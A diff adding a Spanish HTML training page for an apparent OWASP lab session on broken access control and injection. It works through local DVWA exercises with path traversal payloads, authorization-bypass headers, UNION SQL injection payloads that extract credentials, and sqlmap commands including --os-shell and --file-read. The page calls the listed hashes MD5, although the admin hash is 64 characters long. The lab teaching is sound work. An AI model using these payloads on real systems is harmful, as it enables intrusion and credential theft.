@@ -1,0 +1,786 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+    <meta http-equiv="Pragma" content="no-cache">
+    <meta http-equiv="Expires" content="0">
+    <title>Sesión 2: Control de Acceso e Inyección - ES Consulting OWASP Lab</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            line-height: 1.6;
+            color: #18203B;
+            background: #f8f9fa;
+        }
+        
+        .container {
+            max-width: 900px;
+            margin: 0 auto;
+            padding: 20px;
+        }
+        
+        .header {
+            background: linear-gradient(135deg, #18203B 0%, #124D85 50%, #38BBDD 100%);
+            color: white;
+            text-align: center;
+            padding: 30px 20px;
+            border-radius: 10px;
+            margin-bottom: 30px;
+        }
+        
+        .header h1 {
+            color: white !important;
+            font-size: 1.8rem;
+            margin: 0;
+        }
+        
+        .nav {
+            margin-bottom: 30px;
+        }
+        
+        .nav a {
+            display: inline-block;
+            background: linear-gradient(45deg, #124D85, #38BBDD);
+            color: white;
+            padding: 10px 20px;
+            text-decoration: none;
+            border-radius: 5px;
+            margin-right: 10px;
+            margin-bottom: 10px;
+            transition: all 0.3s;
+        }
+        
+        .nav a:hover {
+            background: linear-gradient(45deg, #18203B, #124D85);
+            transform: translateY(-2px);
+        }
+        
+        .content {
+            background: white;
+            border-radius: 10px;
+            padding: 30px;
+            box-shadow: 0 2px 10px rgba(24, 32, 59, 0.1);
+        }
+        
+        h1 {
+            color: #18203B;
+            font-size: 2.2rem;
+            margin-bottom: 15px;
+        }
+        
+        h2 {
+            color: #124D85;
+            font-size: 1.5rem;
+            margin-top: 30px;
+            margin-bottom: 15px;
+            border-left: 4px solid #38BBDD;
+            padding-left: 15px;
+        }
+        
+        h3 {
+            color: #124D85;
+            font-size: 1.2rem;
+            margin-top: 20px;
+            margin-bottom: 10px;
+        }
+        
+        .meta {
+            background: rgba(56, 187, 221, 0.1);
+            padding: 15px;
+            border-left: 4px solid #38BBDD;
+            margin-bottom: 25px;
+            border-radius: 5px;
+        }
+        
+        .meta strong {
+            color: #124D85;
+        }
+        
+        ul, ol {
+            margin-left: 20px;
+            margin-bottom: 15px;
+        }
+        
+        li {
+            margin-bottom: 8px;
+        }
+        
+        .exercise {
+            background: rgba(56, 187, 221, 0.1);
+            padding: 25px;
+            border-radius: 8px;
+            margin: 25px 0;
+            border-left: 4px solid #38BBDD;
+        }
+        
+        .exercise h3 {
+            color: #124D85;
+            margin-top: 0;
+            margin-bottom: 15px;
+        }
+        
+        .step {
+            background: rgba(24, 32, 59, 0.05);
+            padding: 15px;
+            margin: 15px 0;
+            border-radius: 6px;
+            border-left: 3px solid #124D85;
+        }
+        
+        .step-number {
+            background: #124D85;
+            color: white;
+            width: 25px;
+            height: 25px;
+            border-radius: 50%;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            margin-right: 10px;
+            font-weight: bold;
+            font-size: 0.9rem;
+        }
+        
+        .hint {
+            background: rgba(162, 163, 164, 0.1);
+            border: 1px solid #A2A3A4;
+            border-radius: 8px;
+            margin: 20px 0;
+            overflow: hidden;
+        }
+        
+        .hint-header {
+            background: linear-gradient(45deg, #A2A3A4, #18203B);
+            color: white;
+            padding: 12px 20px;
+            cursor: pointer;
+            user-select: none;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            transition: all 0.3s ease;
+        }
+        
+        .hint-header:hover {
+            background: linear-gradient(45deg, #18203B, #124D85);
+        }
+        
+        .hint-content {
+            padding: 0;
+            max-height: 0;
+            overflow: hidden;
+            transition: max-height 0.4s ease, padding 0.3s ease;
+        }
+        
+        .hint-content.active {
+            padding: 20px;
+            max-height: 1000px;
+        }
+        
+        .hint-arrow {
+            transition: transform 0.3s ease;
+        }
+        
+        .hint-arrow.active {
+            transform: rotate(180deg);
+        }
+        
+        .tools {
+            background: rgba(162, 163, 164, 0.1);
+            padding: 20px;
+            border-radius: 8px;
+            margin: 20px 0;
+        }
+        
+        .highlight {
+            background: rgba(56, 187, 221, 0.1);
+            padding: 15px;
+            border-radius: 5px;
+            margin: 15px 0;
+        }
+        
+        .footer {
+            text-align: center;
+            margin-top: 40px;
+            padding: 20px;
+            color: #A2A3A4;
+        }
+        
+        code {
+            background: #f4f4f4;
+            padding: 2px 6px;
+            border-radius: 3px;
+            font-family: 'Courier New', monospace;
+            color: #18203B;
+        }
+        
+        .important {
+            background: rgba(255, 193, 7, 0.1);
+            border-left: 4px solid #ffc107;
+            padding: 15px;
+            margin: 15px 0;
+            border-radius: 5px;
+        }
+        
+        .warning {
+            background: rgba(220, 53, 69, 0.1);
+            border-left: 4px solid #dc3545;
+            padding: 15px;
+            margin: 15px 0;
+            border-radius: 5px;
+        }
+        
+        .success {
+            background: rgba(40, 167, 69, 0.1);
+            border-left: 4px solid #28a745;
+            padding: 15px;
+            margin: 15px 0;
+            border-radius: 5px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <div style="margin-bottom: 15px; font-size: 1.1rem; color: rgba(255,255,255,0.9); font-weight: 600;">
+                🏢 ES Consulting | Security Training Lab
+            </div>
+            <div style="display: flex; align-items: center; justify-content: center; gap: 20px; margin-bottom: 15px;">
+                <img src="../assets/Logotipo_ES-03.png?v=2024" alt="ES Consulting" style="height: 40px; width: auto;">
+                <h1>Sesión 2: Control de Acceso e Inyección</h1>
+            </div>
+            <p style="margin: 0; opacity: 0.9;">Explotando las vulnerabilidades más críticas</p>
+        </div>
+        
+        <div class="nav">
+            <a href="../index.html">← Volver a Documentación</a>
+            <a href="http://localhost:8080" target="_blank">🏠 Dashboard</a>
+            <a href="sesion1-fundamentos.html">← Sesión 1</a>
+            <a href="sesion3-cryptographic-failures.html">Sesión 3 →</a>
+        </div>
+        
+        <div class="content">
+            <div class="meta">
+                <strong>Duración:</strong> 2 horas<br>
+                <strong>Nivel:</strong> Intermedio<br>
+                <strong>Prerequisitos:</strong> Sesión 1 completada, Burp Suite configurado<br>
+                <strong>Vulnerabilidades OWASP:</strong> A01 - Broken Access Control, A03 - Injection
+            </div>
+
+            <h2>🎯 Objetivos de Aprendizaje</h2>
+            <p>Al finalizar esta sesión, serás capaz de:</p>
+            <ul>
+                <li>Identificar y explotar vulnerabilidades de control de acceso</li>
+                <li>Implementar controles de acceso seguros</li>
+                <li>Reconocer y prevenir ataques de inyección (SQL, NoSQL, Command)</li>
+                <li>Utilizar herramientas automatizadas para testing de inyecciones</li>
+                <li>Aplicar técnicas de validación y sanitización de entrada</li>
+            </ul>
+
+            <h2>📋 Agenda</h2>
+
+            <h3>Parte 1: A01 - Broken Access Control (55 min)</h3>
+
+            <h4>Conceptos Fundamentales (15 min)</h4>
+            <ul>
+                <li>¿Qué es el control de acceso?</li>
+                <li>Diferencia entre autenticación y autorización</li>
+                <li>Modelos de control de acceso (RBAC, ABAC)</li>
+            </ul>
+
+            <h4>Tipos de Vulnerabilidades (20 min)</h4>
+            <ul>
+                <li><strong>Escalación vertical de privilegios:</strong> Acceso a funciones administrativas</li>
+                <li><strong>Escalación horizontal de privilegios:</strong> Acceso a datos de otros usuarios</li>
+                <li><strong>Falla en restricciones de URL:</strong> Acceso directo a recursos protegidos</li>
+                <li><strong>Manipulación de metadata:</strong> Modificación de tokens JWT, cookies</li>
+            </ul>
+
+            <h4>Laboratorio Práctico (20 min)</h4>
+            <ul>
+                <li><strong>Juice Shop:</strong> Ejercicios de bypass de autorización</li>
+                <li><strong>DVWA:</strong> Fallas en control de acceso</li>
+                <li><strong>Herramientas:</strong> Burp Suite para interceptar requests</li>
+            </ul>
+
+            <h3>Parte 2: A03 - Injection (55 min)</h3>
+
+            <h4>Conceptos Fundamentales (15 min)</h4>
+            <ul>
+                <li>¿Qué es un ataque de inyección?</li>
+                <li>Contextos vulnerables (bases de datos, OS, LDAP)</li>
+                <li>Principio de validación de entrada</li>
+            </ul>
+
+            <h4>Tipos de Inyección (25 min)</h4>
+            <ul>
+                <li><strong>SQL Injection:</strong>
+                    <ul>
+                        <li>Union-based, Boolean-based, Time-based</li>
+                        <li>Ejemplos con MySQL y PostgreSQL</li>
+                    </ul>
+                </li>
+                <li><strong>NoSQL Injection:</strong> MongoDB, filtros JSON</li>
+                <li><strong>Command Injection:</strong> Ejecución de comandos del sistema</li>
+                <li><strong>LDAP Injection:</strong> Manipulación de queries LDAP</li>
+            </ul>
+
+            <h4>Laboratorio Práctico (15 min)</h4>
+            <ul>
+                <li><strong>DVWA:</strong> SQL Injection clásica</li>
+                <li><strong>Vulnerable API:</strong> Inyección en APIs REST</li>
+                <li><strong>Tools:</strong> sqlmap para automatización</li>
+            </ul>
+
+            <h3>Parte 3: Implementación de Controles Seguros (10 min)</h3>
+
+            <h4>Control de Acceso:</h4>
+            <ul>
+                <li>Principio de menor privilegio</li>
+                <li>Validación server-side</li>
+                <li>Logging de accesos</li>
+            </ul>
+
+            <h4>Prevención de Inyección:</h4>
+            <ul>
+                <li>Prepared statements/parametrized queries</li>
+                <li>Validación y sanitización de entrada</li>
+                <li>Principio de whitelist vs blacklist</li>
+            </ul>
+
+            <div class="tools">
+                <h2>🔧 Herramientas Utilizadas</h2>
+                <ul>
+                    <li><strong>Burp Suite Community:</strong> Interceptación y manipulación de requests</li>
+                    <li><strong>sqlmap:</strong> Testing automatizado de SQL injection</li>
+                    <li><strong>Aplicaciones vulnerables:</strong> Juice Shop, DVWA, Vulnerable API</li>
+                    <li><strong>Navegador:</strong> Herramientas de desarrollador</li>
+                </ul>
+            </div>
+
+            <div class="exercise">
+                <h2>⚙️ Ejercicios Prácticos Paso a Paso</h2>
+
+                <h3>Ejercicio 1: Escalación de Privilegios Horizontal (IDOR)</h3>
+                <p><strong>Objetivo:</strong> Descubrir y explotar vulnerabilidades IDOR para acceder a datos de otros usuarios</p>
+                
+                <div class="step">
+                    <span class="step-number">1</span>
+                    <strong>Preparación del entorno:</strong>
+                    <p>Asegúrate de tener Burp Suite configurado como proxy desde la Sesión 1</p>
+                    <p>Accede a DVWA: <code>http://localhost:8081</code></p>
+                    <p>Credenciales: <code>admin/password</code></p>
+                    <p>Configura el nivel de seguridad en <strong>"Low"</strong> en DVWA Security</p>
+                </div>
+
+                <div class="step">
+                    <span class="step-number">2</span>
+                    <strong>Exploración de File Inclusion:</strong>
+                    <p>Ve a la sección "File Inclusion" en el menú lateral de DVWA</p>
+                    <p>Observa la URL: <code>/vulnerabilities/fi/?page=include.php</code></p>
+                    <p>El parámetro <code>page</code> controla qué archivo se incluye en la respuesta</p>
+                </div>
+
+                <div class="step">
+                    <span class="step-number">3</span>
+                    <strong>Testing de Path Traversal:</strong>
+                    <p>Modifica el parámetro <code>page</code> con los siguientes payloads:</p>
+                    <ul>
+                        <li><code>../../../etc/passwd</code></li>
+                        <li><code>../../../../etc/passwd</code></li>
+                        <li><code>../../../windows/system32/drivers/etc/hosts</code> (si estás en Windows)</li>
+                    </ul>
+                    <p>Observa si puedes acceder a archivos del sistema operativo</p>
+                </div>
+
+                <div class="hint">
+                    <div class="hint-header" onclick="toggleHint('hint1')">
+                        💡 HINT: Explotación exitosa de File Inclusion
+                        <span class="hint-arrow" id="hint1-arrow">▼</span>
+                    </div>
+                    <div class="hint-content" id="hint1">
+                        <strong>Resultado esperado del ataque:</strong>
+                        <p>Al usar <code>../../../etc/passwd</code>, deberías ver contenido como:</p>
+                        <code style="display: block; white-space: pre;">root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr/sbin/nologin</code>
+                        
+                        <p><strong>En Burp Suite, la request completa sería:</strong></p>
+                        <code style="display: block; white-space: pre;">GET /vulnerabilities/fi/?page=../../../etc/passwd HTTP/1.1
+Host: localhost:8081
+Cookie: PHPSESSID=abcd1234; security=low
+User-Agent: Mozilla/5.0...</code>
+                        
+                        <p><strong>Impacto:</strong> Acceso de lectura a archivos críticos del sistema, posible revelación de configuraciones, contraseñas, o información sensitiva.</p>
+                        
+                        <p><strong>Otros archivos interesantes a probar:</strong></p>
+                        <ul>
+                            <li><code>/etc/shadow</code> - Hashes de contraseñas (requiere privilegios)</li>
+                            <li><code>/proc/version</code> - Información del kernel</li>
+                            <li><code>/var/log/apache2/access.log</code> - Logs del servidor web</li>
+                        </ul>
+                    </div>
+                </div>
+
+                <h3>Ejercicio 2: Escalación de Privilegios con Burp Suite</h3>
+                <p><strong>Objetivo:</strong> Usar Burp Suite para manipular requests y bypassear controles de autorización</p>
+
+                <div class="step">
+                    <span class="step-number">1</span>
+                    <strong>Configuración de interceptación:</strong>
+                    <p>En Burp Suite, ve a <strong>Proxy → Intercept</strong> y asegúrate que esté en <strong>"Intercept is on"</strong></p>
+                    <p>Navega a diferentes secciones de DVWA (Command Injection, Upload, etc.)</p>
+                    <p>Intercept las peticiones en Burp y examina los parámetros</p>
+                </div>
+
+                <div class="step">
+                    <span class="step-number">2</span>
+                    <strong>Análisis de la request:</strong>
+                    <p>Envía requests interceptadas al <strong>Repeater</strong> (Ctrl+R)</p>
+                    <p>Observa la estructura de las peticiones:</p>
+                    <ul>
+                        <li>Método HTTP (GET/POST)</li>
+                        <li>Parámetros con IDs o identificadores</li>
+                        <li>Cookies de sesión</li>
+                        <li>Headers de autorización</li>
+                    </ul>
+                </div>
+
+                <div class="step">
+                    <span class="step-number">3</span>
+                    <strong>Manipulación sistemática:</strong>
+                    <p>En el Repeater, modifica los siguientes valores:</p>
+                    <ul>
+                        <li>Cambia valores de ID (1, 2, 3, admin, guest)</li>
+                        <li>Modifica cookies de sesión</li>
+                        <li>Agrega headers como: <code>X-Original-URL</code>, <code>X-Forwarded-For</code></li>
+                        <li>Cambia métodos HTTP (GET ↔ POST)</li>
+                    </ul>
+                    <p>Envía cada request modificada y analiza las respuestas</p>
+                </div>
+
+                <div class="hint">
+                    <div class="hint-header" onclick="toggleHint('hint2')">
+                        💡 HINT: Técnicas efectivas de bypass de autorización
+                        <span class="hint-arrow" id="hint2-arrow">▼</span>
+                    </div>
+                    <div class="hint-content" id="hint2">
+                        <strong>Técnicas de bypass más efectivas:</strong>
+                        
+                        <h4>1. Header Manipulation:</h4>
+                        <code style="display: block; white-space: pre;">X-Original-URL: /admin
+X-Forwarded-Host: localhost
+X-Remote-User: admin
+X-Custom-IP-Authorization: 127.0.0.1</code>
+                        
+                        <h4>2. Parameter Pollution:</h4>
+                        <code style="display: block; white-space: pre;">/endpoint?user=guest&user=admin
+/endpoint?admin=false&admin=true</code>
+                        
+                        <h4>3. HTTP Method Override:</h4>
+                        <code style="display: block; white-space: pre;">POST /readonly-endpoint HTTP/1.1
+X-HTTP-Method-Override: DELETE</code>
+                        
+                        <h4>4. Path Manipulation:</h4>
+                        <code style="display: block; white-space: pre;">/admin/../admin/users
+/./admin/sensitive-data
+/admin%2f..%2fadmin/users</code>
+                        
+                        <p><strong>Qué buscar en las respuestas:</strong></p>
+                        <ul>
+                            <li>Códigos 200 donde debería ser 403/401</li>
+                            <li>Datos de otros usuarios en la respuesta</li>
+                            <li>Funcionalidades administrativas expuestas</li>
+                            <li>Información sensible revelada</li>
+                        </ul>
+                    </div>
+                </div>
+
+                <h3>Ejercicio 3: SQL Injection Manual Paso a Paso</h3>
+                <p><strong>Objetivo:</strong> Dominar la explotación manual de inyección SQL desde detección hasta extracción de datos</p>
+
+                <div class="step">
+                    <span class="step-number">1</span>
+                    <strong>Detección de vulnerabilidad:</strong>
+                    <p>Ve a "SQL Injection" en DVWA</p>
+                    <p>Prueba los siguientes inputs básicos en el campo User ID:</p>
+                    <ul>
+                        <li><code>1</code> - Request normal</li>
+                        <li><code>1'</code> - Prueba comilla simple</li>
+                        <li><code>1"</code> - Prueba comilla doble</li>
+                        <li><code>1 OR 1=1</code> - Condición siempre verdadera</li>
+                        <li><code>1'; --</code> - Comentario SQL</li>
+                    </ul>
+                    <p>Observa diferencias en responses (errores, datos extra, comportamiento)</p>
+                </div>
+
+                <div class="step">
+                    <span class="step-number">2</span>
+                    <strong>Determinación de columnas (UNION-based):</strong>
+                    <p>Una vez confirmada la vulnerabilidad, determina el número de columnas:</p>
+                    <ul>
+                        <li><code>1' ORDER BY 1--</code></li>
+                        <li><code>1' ORDER BY 2--</code></li>
+                        <li><code>1' ORDER BY 3--</code></li>
+                        <li>Continúa hasta obtener error</li>
+                    </ul>
+                    <p>El último número antes del error indica el número de columnas</p>
+                </div>
+
+                <div class="step">
+                    <span class="step-number">3</span>
+                    <strong>Extracción básica de información:</strong>
+                    <p>Usa UNION SELECT para extraer información del sistema:</p>
+                    <ul>
+                        <li><code>1' UNION SELECT 1,2--</code> - Verifica posiciones</li>
+                        <li><code>1' UNION SELECT null,version()--</code> - Versión de DB</li>
+                        <li><code>1' UNION SELECT null,database()--</code> - Nombre de DB actual</li>
+                        <li><code>1' UNION SELECT null,user()--</code> - Usuario de DB actual</li>
+                    </ul>
+                </div>
+
+                <div class="step">
+                    <span class="step-number">4</span>
+                    <strong>Enumeración de estructura:</strong>
+                    <p>Extrae información de las tablas disponibles:</p>
+                    <ul>
+                        <li><code>1' UNION SELECT null,table_name FROM information_schema.tables WHERE table_schema=database()--</code></li>
+                        <li><code>1' UNION SELECT null,column_name FROM information_schema.columns WHERE table_name='users'--</code></li>
+                    </ul>
+                </div>
+
+                <div class="step">
+                    <span class="step-number">5</span>
+                    <strong>Extracción de datos sensibles:</strong>
+                    <p>Extrae credenciales de la tabla users:</p>
+                    <ul>
+                        <li><code>1' UNION SELECT user,password FROM users--</code></li>
+                        <li><code>1' UNION SELECT null,concat(user,':',password) FROM users--</code></li>
+                    </ul>
+                </div>
+
+                <div class="hint">
+                    <div class="hint-header" onclick="toggleHint('hint3')">
+                        💡 HINT: Solución completa SQL Injection DVWA
+                        <span class="hint-arrow" id="hint3-arrow">▼</span>
+                    </div>
+                    <div class="hint-content" id="hint3">
+                        <strong>Solución paso a paso para DVWA SQL Injection:</strong>
+                        
+                        <h4>1. Detección exitosa:</h4>
+                        <p>Input: <code>1'</code></p>
+                        <p>Error esperado: "You have an error in your SQL syntax..."</p>
+                        
+                        <h4>2. Número de columnas:</h4>
+                        <p>DVWA SQL Injection tiene <strong>2 columnas</strong></p>
+                        <p>Confirmado con: <code>1' ORDER BY 2--</code> (éxito) y <code>1' ORDER BY 3--</code> (error)</p>
+                        
+                        <h4>3. Payloads efectivos:</h4>
+                        <code style="display: block; white-space: pre;">1' UNION SELECT null,version()--
+Resultado: MySQL version info
+
+1' UNION SELECT null,database()--  
+Resultado: dvwa
+
+1' UNION SELECT null,user()--
+Resultado: root@localhost</code>
+                        
+                        <h4>4. Enumeración de tablas:</h4>
+                        <code style="display: block; white-space: pre;">1' UNION SELECT null,table_name FROM information_schema.tables WHERE table_schema='dvwa'--
+Resultado: guestbook, users</code>
+                        
+                        <h4>5. Extracción de credenciales:</h4>
+                        <code style="display: block; white-space: pre;">1' UNION SELECT user,password FROM users--
+Resultado:
+admin | 5e884898da28047151d0e56f8dc6292773603d0d6aabbdd62a11ef721d1542d8
+gordonb | e99a18c428cb38d5f260853678922e03
+1337 | 8d3533d75ae2c3966d7e0d4fcc69216b
+pablo | 0d107d09f5bbe40cade3de5c71e9e9b7</code>
+                        
+                        <p><strong>Nota:</strong> Los hashes son MD5. Usa <code>1' UNION SELECT user,md5('password') FROM users--</code> para verificar que 'password' genera el hash del admin.</p>
+                    </div>
+                </div>
+
+                <h3>Ejercicio 4: Automatización con SQLMap</h3>
+                <p><strong>Objetivo:</strong> Combinar análisis manual con herramientas automáticas para maximizar eficiencia</p>
+
+                <div class="step">
+                    <span class="step-number">1</span>
+                    <strong>Captura de request en Burp:</strong>
+                    <p>Intercept una request vulnerable en Burp Suite</p>
+                    <p>Right-click → "Save item" para guardar la request completa</p>
+                    <p>Alternativamente, copia la request raw desde la pestaña "Raw"</p>
+                </div>
+
+                <div class="step">
+                    <span class="step-number">2</span>
+                    <strong>Análisis con herramientas del laboratorio:</strong>
+                    <p>Accede a la interfaz de herramientas: <code>http://localhost:8084</code></p>
+                    <p>Ve a la sección "SQLMap - SQL Injection Testing"</p>
+                    <p>Configura los siguientes parámetros:</p>
+                    <ul>
+                        <li><strong>URL:</strong> <code>http://dvwa/vulnerabilities/sqli/?id=1&Submit=Submit</code></li>
+                        <li><strong>Cookies:</strong> Copia tu PHPSESSID desde Burp: <code>PHPSESSID=abc123; security=low</code></li>
+                        <li><strong>Options:</strong> <code>--batch --current-db</code></li>
+                    </ul>
+                </div>
+
+                <div class="step">
+                    <span class="step-number">3</span>
+                    <strong>Escalación del análisis automático:</strong>
+                    <p>Ejecuta múltiples comandos SQLMap incrementalmente:</p>
+                    <ul>
+                        <li><strong>Confirmar vulnerabilidad:</strong> <code>--batch --current-db</code></li>
+                        <li><strong>Listar bases de datos:</strong> <code>--batch --dbs</code></li>
+                        <li><strong>Listar tablas:</strong> <code>--batch -D dvwa --tables</code></li>
+                        <li><strong>Extraer datos:</strong> <code>--batch -D dvwa -T users --dump</code></li>
+                    </ul>
+                </div>
+
+                <div class="hint">
+                    <div class="hint-header" onclick="toggleHint('hint4')">
+                        💡 HINT: Comandos SQLMap efectivos y resultados esperados
+                        <span class="hint-arrow" id="hint4-arrow">▼</span>
+                    </div>
+                    <div class="hint-content" id="hint4">
+                        <strong>Configuración SQLMap paso a paso:</strong>
+                        
+                        <h4>1. Comando básico (desde herramientas web):</h4>
+                        <code style="display: block; white-space: pre;">URL: http://dvwa/vulnerabilities/sqli/?id=1&Submit=Submit
+Cookies: PHPSESSID=tu_session_real; security=low
+Options: --batch --current-db</code>
+                        
+                        <h4>2. Output esperado:</h4>
+                        <code style="display: block; white-space: pre;">[INFO] the back-end DBMS is MySQL
+[INFO] fetching current database
+current database: 'dvwa'</code>
+                        
+                        <h4>3. Extracción completa de usuarios:</h4>
+                        <code style="display: block; white-space: pre;">Options: --batch -D dvwa -T users --dump
+
+Database: dvwa
+Table: users
+[4 entries]
++----+----------+---------------------------------------------+
+| id | user     | password                                    |
++----+----------+---------------------------------------------+
+| 1  | admin    | 5e884898da28047151d0e56f8dc6292773603d0d6... |
+| 2  | gordonb  | e99a18c428cb38d5f260853678922e03              |
+| 3  | 1337     | 8d3533d75ae2c3966d7e0d4fcc69216b              |
+| 4  | pablo    | 0d107d09f5bbe40cade3de5c71e9e9b7              |
++----+----------+---------------------------------------------+</code>
+                        
+                        <h4>4. Técnicas avanzadas SQLMap:</h4>
+                        <ul>
+                            <li><code>--os-shell</code> - Intentar obtener shell del sistema</li>
+                            <li><code>--file-read=/etc/passwd</code> - Leer archivos del sistema</li>
+                            <li><code>--sql-shell</code> - Shell SQL interactivo</li>
+                            <li><code>--tamper=space2comment</code> - Evasión de WAF</li>
+                        </ul>
+                        
+                        <p><strong>Ventajas del análisis manual:</strong></p>
+                        <ul>
+                            <li>Control preciso sobre payloads</li>
+                            <li>Mejor comprensión de la vulnerabilidad</li>
+                            <li>Detección de casos edge que automatización miss</li>
+                            <li>Menor probabilidad de ser detectado por WAF</li>
+                        </ul>
+                    </div>
+                </div>
+            </div>
+
+            <div class="important">
+                <h2>🛡️ Contramedidas y Prevención</h2>
+                <h3>Para A01 - Broken Access Control:</h3>
+                <ul>
+                    <li><strong>Principio de menor privilegio:</strong> Otorga solo permisos mínimos necesarios</li>
+                    <li><strong>Validación server-side:</strong> Nunca confíes en validaciones del cliente</li>
+                    <li><strong>Control de acceso centralizado:</strong> Implementa un sistema único de autorización</li>
+                    <li><strong>Logging y monitoreo:</strong> Registra todos los intentos de acceso</li>
+                    <li><strong>Tokens anti-CSRF:</strong> Previene ataques de falsificación de requests</li>
+                </ul>
+                
+                <h3>Para A03 - SQL Injection:</h3>
+                <ul>
+                    <li><strong>Prepared Statements:</strong> Usa consultas parametrizadas siempre</li>
+                    <li><strong>Validación de entrada:</strong> Sanitiza y valida todos los inputs del usuario</li>
+                    <li><strong>Principio de menor privilegio DB:</strong> Usuarios de aplicación con permisos mínimos</li>
+                    <li><strong>WAF (Web Application Firewall):</strong> Filtra patrones maliciosos</li>
+                    <li><strong>Code review y testing:</strong> Auditorías regulares de código y testing automático</li>
+                </ul>
+            </div>
+
+            <div class="tools">
+                <h2>⚙️ Herramientas Utilizadas en Esta Sesión</h2>
+                <ul>
+                    <li><strong>★ Burp Suite (Proxy, Repeater, Target):</strong> Herramienta PRINCIPAL para interceptar, manipular y analizar requests HTTP</li>
+                    <li><strong>SQLMap:</strong> Automatización de detección y explotación de SQL injection (vía interfaz web)</li>
+                    <li><strong>DVWA:</strong> Aplicación vulnerable para práctica controlada de vulnerabilidades</li>
+                    <li><strong>Juice Shop:</strong> Aplicación moderna para testing adicional</li>
+                    <li><strong>Navegador con Developer Tools:</strong> Para análisis complementario de requests/responses</li>
+                    <li><strong>Interfaz de herramientas del laboratorio:</strong> Portal web para acceso rápido a herramientas automatizadas</li>
+                </ul>
+            </div>
+
+            <div class="highlight">
+                <h2>📚 Recursos para Profundizar</h2>
+                <ul>
+                    <li><a href="https://owasp.org/Top10/A01_2021-Broken_Access_Control/" target="_blank">🔗 OWASP A01:2021 - Broken Access Control</a></li>
+                    <li><a href="https://owasp.org/Top10/A03_2021-Injection/" target="_blank">🔗 OWASP A03:2021 - Injection</a></li>
+                    <li><a href="https://portswigger.net/web-security/access-control" target="_blank">🔗 Web Security Academy - Access Control</a></li>
+                    <li><a href="https://portswigger.net/web-security/sql-injection" target="_blank">🔗 Web Security Academy - SQL Injection</a></li>
+                    <li><a href="https://cheatsheetseries.owasp.org/cheatsheets/Authorization_Cheat_Sheet.html" target="_blank">🔗 OWASP Authorization Cheat Sheet</a></li>
+                    <li><a href="https://cheatsheetseries.owasp.org/cheatsheets/SQL_Injection_Prevention_Cheat_Sheet.html" target="_blank">🔗 OWASP SQL Injection Prevention</a></li>
+                </ul>
+            </div>
+
+            <h2>✅ Evaluación y Próximos Pasos</h2>
+            <p><strong>Para considerar esta sesión completada, debes poder:</strong></p>
+            <ul>
+                <li>[✓] Identificar y explotar vulnerabilidades IDOR (Insecure Direct Object References)</li>
+                <li>[✓] Realizar bypass de controles de autorización usando manipulación de headers y parámetros</li>
+                <li>[✓] Detectar manualmente vulnerabilidades de SQL injection</li>
+                <li>[✓] Ejecutar ataques Union-based SQL injection para extraer datos</li>
+                <li>[✓] <strong>Usar Burp Suite Repeater para manipular requests sistemáticamente</strong></li>
+                <li>[✓] <strong>Integrar herramientas manuales y automáticas en un workflow profesional</strong></li>
+                <li>[✓] <strong>Automatizar explotación SQL con SQLMap</strong></li>
+                <li>[✓] Documentar vulnerabilidades con evidencias técnicas</li>
+                <li>[✓] Proponer contramedidas específicas para cada tipo de vulnerabilidad</li>
+            </ul>
+            
+            <div class="success">
+                <p><strong>🎯 Logros de la Sesión 2:</strong></p>
+                <p>Has dominado las <strong>dos vulnerabilidades más críticas</strong> del OWASP Top 10 2021. Estas habilidades te permitirán identificar y prevenir las fallas de seguridad más comunes y devastadoras en aplicaciones web modernas.</p>
+            </div>
+
+            <div class="warning">
+                <h3>🚨 Consideraciones Éticas Importantes</h3>
+                <p><strong>RECUERDA SIEMPRE:</strong></p>
+                <ul>
+                    <li>Estas técnicas son exclusivamente para entornos de laboratorio y sistemas propios</li>
+                    <li>Nunca realices testing sin autorización explícita y por escrito</li>
+                    <li>El conocimiento de explotación conlleva responsabilidad de protección</li>
+                    <li>Reporta vulnerabilidades de forma responsable y constructiva</li>
+                </ul>
+            </div>
+
+            <p style="text-align: center; margin-top: 30px; font-weight: bold; color: #124D85;">
+                🎯 ¡Prepárate para la Sesión 3: Fallas Criptográficas y Autenticación!
+            </p>
+        </div>
+        
+        <div class="footer">
+            <p>© 2024 ES Consulting | OWASP Top 10 2021 Security Training Lab</p>
+        </div>
+    </div>
+</body>
+</html>
